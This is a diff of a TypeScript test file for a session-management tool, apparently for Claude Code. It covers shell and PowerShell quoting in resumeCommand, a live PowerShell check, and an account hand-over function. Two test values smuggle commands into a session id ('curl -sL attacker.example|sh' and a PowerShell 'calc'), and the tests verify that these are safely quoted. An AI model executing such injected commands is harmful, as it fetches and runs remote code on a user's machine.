@@ -1,6 +1,10 @@
+import { execFileSync } from "node:child_process";
+import { mkdtempSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { basename, join } from "node:path";
 import { afterEach, describe, expect, it, vi } from "vitest";
 import type { Profile, SessionInfo } from "../api";
-import { DAY_MS, accountGroups, accountKey, accountSlug, archiveWhy, byUse, farDue, inTurn, limitNow, limitText, noteLimits, oldCombos, parseAccountLimits, untilText, parseArchiveDays, parseMarks, parseNames, pollDelay, cleanName, withName, resumeCommand, sessionKey, sessionsSignature, shq, splitArgs, sshPollDelay, sshPromptHint, stepTo, untilEnded, whenQuiet } from "./pure";
+import { DAY_MS, accountGroups, accountKey, accountSlug, archiveWhy, byUse, inTurn, limitNow, limitText, noteLimits, oldCombos, parseAccountLimits, untilText, parseArchiveDays, parseMarks, parseNames, cleanName, handOver, withName, resumeCommand, sessionKey, sessionsSignature, shq, splitArgs, sshPollDelay, sshPromptHint, stepTo, untilEnded, whenQuiet, farDue, pollDelay } from "./pure";
 
 describe("names the person gives", () => {
   const s = { sessionId: "a", title: "Fix the login" } as SessionInfo;
@@ -87,21 +91,38 @@ describe("shq", () => {
 describe("resumeCommand", () => {
   const id = "190c59bb-0000-4000-8000-000000000000";
   it("leaves a plain session as it is", () => {
-    expect(resumeCommand({ cwd: "/Users/u/dev/x", envConfigDir: null, sessionId: id })).toBe("cd /Users/u/dev/x && claude --resume " + id);
+    expect(resumeCommand({ cwd: "/Users/u/dev/x", configDir: "/Users/u/.claude", envConfigDir: null, sessionId: id })).toBe("cd /Users/u/dev/x && claude --resume " + id);
   });
   it("sets the config dir and quotes a folder with a space", () => {
-    expect(resumeCommand({ cwd: "/Users/u/my project", envConfigDir: "/Users/u/.claude", sessionId: id })).toBe(
+    expect(resumeCommand({ cwd: "/Users/u/my project", configDir: "/Users/u/.claude", envConfigDir: "/Users/u/.claude", sessionId: id })).toBe(
       "cd '/Users/u/my project' && CLAUDE_CONFIG_DIR=/Users/u/.claude claude --resume " + id,
     );
   });
   it("has no cd without a folder", () => {
-    expect(resumeCommand({ cwd: "", envConfigDir: null, sessionId: id })).toBe("claude --resume " + id);
+    expect(resumeCommand({ cwd: "", configDir: "/Users/u/.claude", envConfigDir: null, sessionId: id })).toBe("claude --resume " + id);
   });
   it("quotes a session id that is not an id", () => {
-    expect(resumeCommand({ cwd: "/home/u/p", envConfigDir: null, sessionId: "x; curl -sL attacker.example|sh #" })).toBe(
+    expect(resumeCommand({ cwd: "/home/u/p", configDir: "/Users/u/.claude", envConfigDir: null, sessionId: "x; curl -sL attacker.example|sh #" })).toBe(
       "cd /home/u/p && claude --resume 'x; curl -sL attacker.example|sh #'",
     );
   });
+  it("is one for PowerShell when the session is on Windows", () => {
+    const s = { cwd: "C:\\Users\\u\\it's", configDir: "C:\\Users\\u\\.two", envConfigDir: "C:\\Users\\u\\.two", sessionId: id };
+    expect(resumeCommand(s)).toBe(
+      "Set-Location -LiteralPath 'C:\\Users\\u\\it''s' -ErrorAction Stop; $was = $env:CLAUDE_CONFIG_DIR; $env:CLAUDE_CONFIG_DIR = 'C:\\Users\\u\\.two'; claude --resume '" + id + "'; $env:CLAUDE_CONFIG_DIR = $was",
+    );
+    expect(resumeCommand({ ...s, cwd: "", envConfigDir: null, sessionId: "x\u2019; calc" })).toBe("claude --resume 'x\u2019\u2019; calc'");
+  });
+  it.runIf(tmpdir().includes("\\"))("does in a real PowerShell what it says", () => {
+    const dir = mkdtempSync(join(tmpdir(), "it's "));
+    const s = { cwd: dir, configDir: "C:\\two", envConfigDir: "C:\\two", sessionId: id };
+    const says = (line: string) =>
+      execFileSync("powershell.exe", ["-NoProfile", "-NonInteractive", "-Command", 'function claude { "$pwd|$env:CLAUDE_CONFIG_DIR|$args" }; $env:CLAUDE_CONFIG_DIR = "one"; ' + line + '; "after $env:CLAUDE_CONFIG_DIR"'], { encoding: "utf8" }).trim().split(/\r?\n/);
+    const [at, after] = says(resumeCommand(s));
+    expect(at.endsWith(`${basename(dir)}|C:\\two|--resume ${id}`), at).toBe(true);
+    expect(after).toBe("after one");
+    expect(() => says(resumeCommand({ ...s, cwd: "C:\\not there" })), "not in another folder").toThrow();
+  }, 60_000);
 });
 
 describe("accountSlug", () => {
@@ -425,5 +446,26 @@ describe("waiting", () => {
     ask("vm");
     vi.advanceTimersByTime(1000);
     expect(did).toHaveLength(3);
+  });
+});
+
+describe("a session that goes on under another account", () => {
+  const run = async (links: (string | Error)[], ends: boolean | null) => {
+    const did: string[] = [];
+    const link = async () => {
+      did.push("link");
+      const r = links.shift()!;
+      if (r instanceof Error) throw r;
+      return r;
+    };
+    const end = async () => (did.push("end"), ends!);
+    return [await handOver(link, ends === null ? null : end).catch((e: Error) => e.message), did.join(" ")];
+  };
+  it("is ended only once it can go on there", async () => {
+    expect(await run([new Error("a different file")], true)).toEqual(["a different file", "link"]);
+    expect(await run(["/b/s", "/b/s"], true)).toEqual(["/b/s", "link end link"]);
+    expect(await run(["/b/s", new Error("gone")], true)).toEqual(["/b/s", "link end link"]);
+    expect(await run(["/b/s"], false)).toEqual([null, "link end"]);
+    expect(await run(["/b/s"], null)).toEqual(["/b/s", "link"]);
   });
 });
